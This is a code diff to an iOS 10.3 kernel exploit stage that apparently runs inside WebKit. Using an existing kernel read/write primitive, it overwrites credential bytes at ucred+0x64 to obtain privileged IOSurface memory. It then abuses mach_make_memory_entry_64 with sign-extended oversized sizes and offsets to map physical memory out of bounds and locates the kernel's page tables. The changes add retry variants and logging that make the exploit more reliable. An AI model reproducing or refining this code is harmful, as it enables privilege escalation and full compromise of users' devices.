@@ -14,6 +14,11 @@
 #import <mach/mach.h>
 #import <dlfcn.h>
 #import <CoreFoundation/CoreFoundation.h>
+
+/* IOSurface, resolved through the dyld cache at load time. */
+typedef struct __IOSurface *IOSurfaceRef;
+extern IOSurfaceRef IOSurfaceCreate(CFDictionaryRef properties);
+extern void *IOSurfaceGetBaseAddress(IOSurfaceRef buffer);
 /* The 10.3 SDK ships a stub mach_vm.h; declare what we need (same approach
    as the vendored kernel_memory.h). */
 extern kern_return_t mach_vm_map(vm_map_t, mach_vm_address_t *, mach_vm_size_t,
@@ -26,6 +31,7 @@ extern kern_return_t mach_make_memory_entry_64(vm_map_t, memory_object_size_t *,
 
 extern mach_port_t g_tfp0;
 extern int tf_kvread32(mach_port_t, uint32_t, uint32_t *);
+extern void phys_log(const char *m);
 extern int tf_kvwrite32(mach_port_t, uint32_t, uint32_t);
 
 static mach_port_t g_oob = MACH_PORT_NULL;
@@ -128,16 +134,16 @@ static void ios_set_str(CFMutableDictionaryRef d, const char *k, const char *v)
 int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb)
 {
     g_kbase = kb;
-    void *iokit = dlopen("/System/Library/Frameworks/IOSurface.framework/IOSurface", RTLD_NOW);
-    if (!iokit) { NSLog(@"TESSERA-PHYS no iokit"); return -1; }
-    void *(*p_create)(CFDictionaryRef) = (void *(*)(CFDictionaryRef))dlsym(iokit, "IOSurfaceCreate");
-    void *(*p_base)(void *) = (void *(*)(void *))dlsym(iokit, "IOSurfaceGetBaseAddress");
-    if (!p_create || !p_base) { NSLog(@"TESSERA-PHYS no syms"); return -1; }
+    /* IOSurface is in the dyld shared cache with no file on disk, so bind to
+       the copy WebKit already has instead of dlopen()ing a path. */
+    void *(*p_create)(CFDictionaryRef) = (void *(*)(CFDictionaryRef))IOSurfaceCreate;
+    void *(*p_base)(void *) = (void *(*)(void *))IOSurfaceGetBaseAddress;
+    if (!p_create || !p_base) { NSLog(@"TESSERA-PHYS no syms"); phys_log("phys: no syms"); return -1; }
 
     /* IOSurface only hands out PurpleGfxMem surfaces to a credential whose
        gmuid is 0; procyon writes the same 20 bytes at ucred+0x64. */
     uint32_t cr = ucred;
-    if (!cr) { NSLog(@"TESSERA-PHYS no ucred"); return -1; }
+    if (!cr) { NSLog(@"TESSERA-PHYS no ucred"); phys_log("phys: no ucred"); return -1; }
     uint8_t orig[20];
     for (int i = 0; i < 20; i += 4) { uint32_t v = 0; tf_kvread32(g_tfp0, cr + 0x64 + i, &v); memcpy(orig + i, &v, 4); }
     for (int i = 0; i < 16; i += 4) tf_kvwrite32(g_tfp0, cr + 0x64 + i, 0);
@@ -159,7 +165,7 @@ int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb)
     for (int i = 0; i < 10 && !surface; i++) surface = p_create(d);
     CFRelease(d);
     int rc = -1;
-    if (!surface) { NSLog(@"TESSERA-PHYS no surface"); goto out; }
+    if (!surface) { NSLog(@"TESSERA-PHYS no surface"); phys_log("phys: surface failed"); goto out; }
     void *base = p_base(surface);
     NSLog(@"TESSERA-PHYS surface=%p base=%p", surface, base);
 
@@ -168,14 +174,29 @@ int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb)
     kern_return_t kr = mach_make_memory_entry_64(self, &sz,
         (memory_object_offset_t)(uintptr_t)base, 0x2000003, &g_surface_entry, MACH_PORT_NULL);
     if (kr != KERN_SUCCESS || g_surface_entry == MACH_PORT_NULL) {
-        NSLog(@"TESSERA-PHYS entry1 kr=0x%x", kr); goto out;
+        NSLog(@"TESSERA-PHYS entry1 kr=0x%x", kr);
+        { char m[64]; snprintf(m, sizeof m, "phys: entry1 kr=0x%x", kr); phys_log(m); }
+        goto out;
     }
-    memory_object_size_t sz2 = 0xffffc000u;
-    kr = mach_make_memory_entry_64(self, &sz2, (memory_object_offset_t)0x8000,
-                                   0x2000003, &g_oob, g_surface_entry);
-    if (kr != KERN_SUCCESS || g_oob == MACH_PORT_NULL) {
-        NSLog(@"TESSERA-PHYS entry2 kr=0x%x", kr); goto out;
+    /* procyon passes these as 64-bit values that sign-extend: size
+       0xffffffff_ffffc000 and offset 0xffffffff_00008000.  Try that first,
+       then the plain 32-bit forms. */
+    struct { memory_object_size_t sz; memory_object_offset_t off; vm_prot_t pr; } tries[4] = {
+        { (memory_object_size_t)0xffffffffffffc000ULL, (memory_object_offset_t)0xffffffff00008000ULL, 0x2000003 },
+        { (memory_object_size_t)0xffffc000ULL,          (memory_object_offset_t)0x8000ULL,           0x2000003 },
+        { (memory_object_size_t)0xffffffffffffc000ULL, (memory_object_offset_t)0xffffffff00008000ULL, 3 },
+        { (memory_object_size_t)0x100000ULL,            (memory_object_offset_t)0x8000ULL,           0x2000003 },
+    };
+    for (int ti = 0; ti < 4; ti++) {
+        memory_object_size_t sz2 = tries[ti].sz;
+        kr = mach_make_memory_entry_64(self, &sz2, tries[ti].off, tries[ti].pr,
+                                       &g_oob, g_surface_entry);
+        { char m[80]; snprintf(m, sizeof m, "phys: entry2 try%d kr=0x%x", ti, kr); phys_log(m); }
+        NSLog(@"TESSERA-PHYS entry2 try%d kr=0x%x", ti, kr);
+        if (kr == KERN_SUCCESS && g_oob != MACH_PORT_NULL) break;
+        g_oob = MACH_PORT_NULL;
     }
+    if (kr != KERN_SUCCESS || g_oob == MACH_PORT_NULL) { goto out; }
 
     /* Find where the object's offset 0 sits in physical memory by scanning
        for the kernel Mach-O header (static base 0x80001000). */
@@ -183,14 +204,18 @@ int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb)
     mach_vm_size_t scansz = 0x2000000;
     kr = mach_vm_map(self, &scan, scansz, 0, VM_FLAGS_ANYWHERE, g_oob, 0, 0,
                      VM_PROT_READ, VM_PROT_READ, VM_INHERIT_NONE);
-    if (kr != KERN_SUCCESS) { NSLog(@"TESSERA-PHYS scan kr=0x%x", kr); goto out; }
+    if (kr != KERN_SUCCESS) {
+        NSLog(@"TESSERA-PHYS scan kr=0x%x", kr);
+        { char m[64]; snprintf(m, sizeof m, "phys: scan kr=0x%x", kr); phys_log(m); }
+        goto out;
+    }
     uint32_t found = 0;
     for (uint32_t off = 0; off < scansz; off += 0x1000) {
         volatile uint32_t *p = (volatile uint32_t *)(uintptr_t)(scan + off);
         if (p[0] == 0xfeedfaceu && p[3] == 2) { found = off; break; }
     }
     mach_vm_deallocate(self, scan, scansz);
-    if (!found) { NSLog(@"TESSERA-PHYS no kernel header"); goto out; }
+    if (!found) { NSLog(@"TESSERA-PHYS no kernel header"); phys_log("phys: no kernel header"); goto out; }
     g_mbase = 0x80001000u - found;
 
     /* kernproc->task->vm_map->pmap->ttep (offsets from the 10.x table) */
@@ -207,6 +232,7 @@ int phys_init(uint32_t ucred, uint32_t kernproc, uint32_t kb)
     tf_kvread32(g_tfp0, kb, &expect);
     got = phys_read32(kvtophys(kb));
     NSLog(@"TESSERA-PHYS verify tfp0=0x%08x phys=0x%08x pa=0x%x", expect, got, kvtophys(kb));
+    { char m[96]; snprintf(m, sizeof m, "phys: verify 0x%x/0x%x pa=0x%x", expect, got, kvtophys(kb)); phys_log(m); }
     g_phys_ok = (expect == got && got != 0xffffffffu);
 
 out:
